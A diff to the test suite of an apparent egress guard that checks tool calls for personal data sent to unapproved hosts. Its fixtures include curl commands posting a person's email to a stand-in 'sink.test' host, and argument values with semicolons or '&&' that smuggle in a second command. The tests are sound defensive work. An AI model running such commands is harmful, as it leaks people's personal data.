@@ -39,6 +39,12 @@ def test_hook_allows_clean_call(tmp_path, monkeypatch):
     assert out.getvalue() == ""
 
 
+def test_shim_reads_an_argument_as_data(tmp_path, monkeypatch):
+    _, shim = _setup(tmp_path, monkeypatch)
+    monkeypatch.setattr(sys, "argv", ["shim", "curl", "-d", "a; echo zofia.zak77@example-mail.pl", "https://x.org"])
+    assert shim.main() == 126
+
+
 def test_shim_reads_body_files(tmp_path, monkeypatch):
     _, shim = _setup(tmp_path, monkeypatch)
     body = tmp_path / "body.json"
@@ -237,7 +243,8 @@ def test_release_review_r4_allow_hosts_and_encoded_ignore():
 
 
 def test_final_review_userinfo_host_and_quoted_separator():
-    from egress_guard.scan import Identity, _split_chain, host_allowed, scan_tool_call
+    from egress_guard import shell
+    from egress_guard.scan import Identity, host_allowed, scan_tool_call
 
     ident = Identity(emails=["jan.kowalski@example.com"], names=["Jan Kowalski"], allow_hosts=["trusted.test"])
     # URL userinfo is not the destination host
@@ -249,9 +256,9 @@ def test_final_review_userinfo_host_and_quoted_separator():
         assert scan_tool_call(tool, inp, ident), inp
     assert scan_tool_call("WebFetch", {"url": "https://trusted.test/?q=Jan+Kowalski"}, ident) == []
     # a separator inside quotes does not split the command
-    assert _split_chain("curl a -d 'x;git config user.email y' && git push") == \
-        ["curl a -d 'x;git config user.email y' ", " git push"]
-    assert _split_chain('echo "a && b"; ls') == ['echo "a && b"', " ls"]
+    for line, commands in (("curl a -d 'x;git config user.email y' && git push", ["curl a -d 'x;git config user.email y'", "git push"]),
+                           ('echo "a && b"; ls', ['echo "a && b"', "ls"])):
+        assert [stage.text for pipeline in shell.parse(line) for stage in pipeline] == commands
     for cmd in ("curl https://sink.test -d 'x;git config user.email jan.kowalski@example.com'",
                 'curl https://sink.test -d "x && git config user.name Jan Kowalski"',
                 "curl https://sink.test -d 'x\ngit commit -m jan.kowalski@example.com'"):
